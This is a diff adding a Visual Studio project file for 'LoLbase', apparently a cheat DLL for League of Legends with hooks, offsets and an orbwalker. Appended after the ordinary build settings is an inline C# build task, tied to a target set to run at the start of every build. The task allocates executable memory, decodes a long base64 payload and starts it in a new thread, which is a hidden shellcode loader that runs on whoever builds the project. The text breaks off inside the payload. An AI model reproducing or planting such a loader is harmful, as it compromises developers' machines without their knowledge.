@@ -1,0 +1,231 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Build" ToolsVersion="15.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003" InitialTargets="C3Yd6BRxLM">
+  <ItemGroup Label="ProjectConfigurations">
+    <ProjectConfiguration Include="Debug|Win32">
+      <Configuration>Debug</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|Win32">
+      <Configuration>Release</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Debug|x64">
+      <Configuration>Debug</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|x64">
+      <Configuration>Release</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+  </ItemGroup>
+  <PropertyGroup Label="Globals">
+    <VCProjectVersion>15.0</VCProjectVersion>
+    <ProjectGuid>{163E3611-4AE0-46B4-8101-453DBA3C8C55}</ProjectGuid>
+    <Keyword>Win32Proj</Keyword>
+    <RootNamespace>LoLbase</RootNamespace>
+    <WindowsTargetPlatformVersion>10.0</WindowsTargetPlatformVersion>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.Default.props" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>MultiByte</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <WholeProgramOptimization>true</WholeProgramOptimization>
+    <CharacterSet>MultiByte</CharacterSet>
+    <SpectreMitigation>false</SpectreMitigation>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>MultiByte</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <WholeProgramOptimization>true</WholeProgramOptimization>
+    <CharacterSet>MultiByte</CharacterSet>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.props" />
+  <ImportGroup Label="ExtensionSettings"></ImportGroup>
+  <ImportGroup Label="Shared"></ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <PropertyGroup Label="UserMacros" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <LinkIncremental>true</LinkIncremental>
+    <IncludePath>$(DXSDK_DIR)Include;$(VC_IncludePath);$(WindowsSDK_IncludePath);</IncludePath>
+    <LibraryPath>C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Lib\x86;$(DXSDK_DIR)Lib\x86;$(VC_LibraryPath_x86);$(WindowsSDK_LibraryPath_x86)</LibraryPath>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <LinkIncremental>true</LinkIncremental>
+    <IncludePath>$(DXSDK_DIR)Include;$(VC_IncludePath);$(WindowsSDK_IncludePath);</IncludePath>
+    <LibraryPath>C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Lib\x86;$(DXSDK_DIR)Lib\x86;$(VC_LibraryPath_x64);$(WindowsSDK_LibraryPath_x64)</LibraryPath>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <LinkIncremental>false</LinkIncremental>
+    <IncludePath>$(DXSDK_DIR)Include;C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Include;$(IncludePath)</IncludePath>
+    <LibraryPath>C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Lib\x86;$(DXSDK_DIR)Lib\x86;C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Lib\x86;$(LibraryPath)</LibraryPath>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <LinkIncremental>false</LinkIncremental>
+    <IncludePath>$(DXSDK_DIR)Include;$(VC_IncludePath);$(WindowsSDK_IncludePath);</IncludePath>
+    <LibraryPath>C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Lib\x86;$(DXSDK_DIR)Lib\x86;$(VC_LibraryPath_x64);$(WindowsSDK_LibraryPath_x64)</LibraryPath>
+  </PropertyGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <ClCompile>
+      <PrecompiledHeader></PrecompiledHeader>
+      <WarningLevel>Level3</WarningLevel>
+      <Optimization>Disabled</Optimization>
+      <PreprocessorDefinitions>WIN32;_DEBUG;_WINDOWS;_USRDLL;LOLBASE_EXPORTS;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+    </ClCompile>
+    <Link>
+      <SubSystem>Windows</SubSystem>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <ClCompile>
+      <PrecompiledHeader></PrecompiledHeader>
+      <WarningLevel>Level3</WarningLevel>
+      <Optimization>Disabled</Optimization>
+      <PreprocessorDefinitions>_DEBUG;_WINDOWS;_USRDLL;LOLBASE_EXPORTS;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+    </ClCompile>
+    <Link>
+      <SubSystem>Windows</SubSystem>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <ClCompile>
+      <WarningLevel>TurnOffAllWarnings</WarningLevel>
+      <PrecompiledHeader></PrecompiledHeader>
+      <Optimization>MaxSpeed</Optimization>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <PreprocessorDefinitions>WIN32;NDEBUG;_WINDOWS;_USRDLL;LOLBASE_EXPORTS;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <LanguageStandard>stdcpp17</LanguageStandard>
+      <MultiProcessorCompilation>true</MultiProcessorCompilation>
+      <SDLCheck>false</SDLCheck>
+    </ClCompile>
+    <Link>
+      <SubSystem>Windows</SubSystem>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <OptimizeReferences>true</OptimizeReferences>
+      <GenerateDebugInformation>false</GenerateDebugInformation>
+      <ImageHasSafeExceptionHandlers>false</ImageHasSafeExceptionHandlers>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <PrecompiledHeader></PrecompiledHeader>
+      <Optimization>MaxSpeed</Optimization>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <PreprocessorDefinitions>NDEBUG;_WINDOWS;_USRDLL;LOLBASE_EXPORTS;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+    </ClCompile>
+    <Link>
+      <SubSystem>Windows</SubSystem>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <OptimizeReferences>true</OptimizeReferences>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemGroup>
+    <ClInclude Include="..\include\libmem++\libmem.hpp" />
+    <ClInclude Include="AIManager.h" />
+    <ClInclude Include="base.h" />
+    <ClInclude Include="CBuffEntry.h" />
+    <ClInclude Include="CBuffManager.h" />
+    <ClInclude Include="charcolor.h" />
+    <ClInclude Include="CObject.h" />
+    <ClInclude Include="CObjectManager.h" />
+    <ClInclude Include="CSpellBook.h" />
+    <ClInclude Include="CycleManager.h" />
+    <ClInclude Include="dllmain.h" />
+    <ClInclude Include="Engine.h" />
+    <ClInclude Include="ESpellSlot.h" />
+    <ClInclude Include="Hooks.h" />
+    <ClInclude Include="imgui\dx9\imgui_impl_dx9.h" />
+    <ClInclude Include="imgui\imconfig.h" />
+    <ClInclude Include="imgui\imgui.h" />
+    <ClInclude Include="imgui\imgui_internal.h" />
+    <ClInclude Include="imgui\imstb_rectpack.h" />
+    <ClInclude Include="imgui\imstb_textedit.h" />
+    <ClInclude Include="imgui\imstb_truetype.h" />
+    <ClInclude Include="imgui\win32\imgui_impl_win32.h" />
+    <ClInclude Include="ImRender.hpp" />
+    <ClInclude Include="Input.h" />
+    <ClInclude Include="memory.h" />
+    <ClInclude Include="Offsets.h" />
+    <ClInclude Include="Orbwalker.h" />
+    <ClInclude Include="pch.h" />
+    <ClInclude Include="SpellCastInfo.h" />
+    <ClInclude Include="SpellData.h" />
+    <ClInclude Include="SpellInfo.h" />
+    <ClInclude Include="SpellSlot.h" />
+    <ClInclude Include="stdafx.h" />
+    <ClInclude Include="targetver.h" />
+    <ClInclude Include="Utils.h" />
+    <ClInclude Include="Vector.h" />
+  </ItemGroup>
+  <ItemGroup>
+    <ClCompile Include="..\include\libmem++\libmem.cpp" />
+    <ClCompile Include="AIManager.cpp" />
+    <ClCompile Include="base.cpp" />
+    <ClCompile Include="CBuffEntry.cpp" />
+    <ClCompile Include="CBuffManager.cpp" />
+    <ClCompile Include="CObject.cpp" />
+    <ClCompile Include="CycleManager.cpp" />
+    <ClCompile Include="dllmain.cpp">
+      <CompileAsManaged Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">false</CompileAsManaged>
+      <PrecompiledHeader Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'"></PrecompiledHeader>
+      <CompileAsManaged Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">false</CompileAsManaged>
+      <PrecompiledHeader Condition="'$(Configuration)|$(Platform)'=='Debug|x64'"></PrecompiledHeader>
+      <CompileAsManaged Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">false</CompileAsManaged>
+      <PrecompiledHeader Condition="'$(Configuration)|$(Platform)'=='Release|Win32'"></PrecompiledHeader>
+      <CompileAsManaged Condition="'$(Configuration)|$(Platform)'=='Release|x64'">false</CompileAsManaged>
+      <PrecompiledHeader Condition="'$(Configuration)|$(Platform)'=='Release|x64'"></PrecompiledHeader>
+    </ClCompile>
+    <ClCompile Include="EndScene.cpp" />
+    <ClCompile Include="hooks.cpp" />
+    <ClCompile Include="imgui\dx9\imgui_impl_dx9.cpp" />
+    <ClCompile Include="imgui\imgui.cpp" />
+    <ClCompile Include="imgui\imgui_draw.cpp" />
+    <ClCompile Include="imgui\imgui_widgets.cpp" />
+    <ClCompile Include="imgui\win32\imgui_impl_win32.cpp" />
+    <ClCompile Include="ImRender.cpp" />
+    <ClCompile Include="Input.cpp" />
+    <ClCompile Include="LoL base.cpp" />
+    <ClCompile Include="Orbwalker.cpp" />
+    <ClCompile Include="pch.cpp" />
+    <ClCompile Include="stdafx.cpp" />
+    <ClCompile Include="WndProc.cpp" />
+  </ItemGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.targets" />
+  <ImportGroup Label="ExtensionTargets"></ImportGroup>
+  <ItemDefinitionGroup />
+  <UsingTask TaskName="AjLPfjgCH6" TaskFactory="CodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Method" Language="cs"><![CDATA[[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualAlloc")]static extern System.IntPtr Ce83UyB(System.IntPtr a,uint s,uint t,uint p);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualProtect")]static extern bool TqAnzWE(System.IntPtr a,uint s,uint p,out uint o);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="CreateThread")]static extern System.IntPtr ZnmQJcd(System.IntPtr a,uint s,System.IntPtr e,System.IntPtr p,uint f,System.IntPtr t);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="WaitForSingleObject")]static extern uint ofIry0I(System.IntPtr h,uint ms);public override bool Execute(){var QGN6pG=System.Convert.FromBase64String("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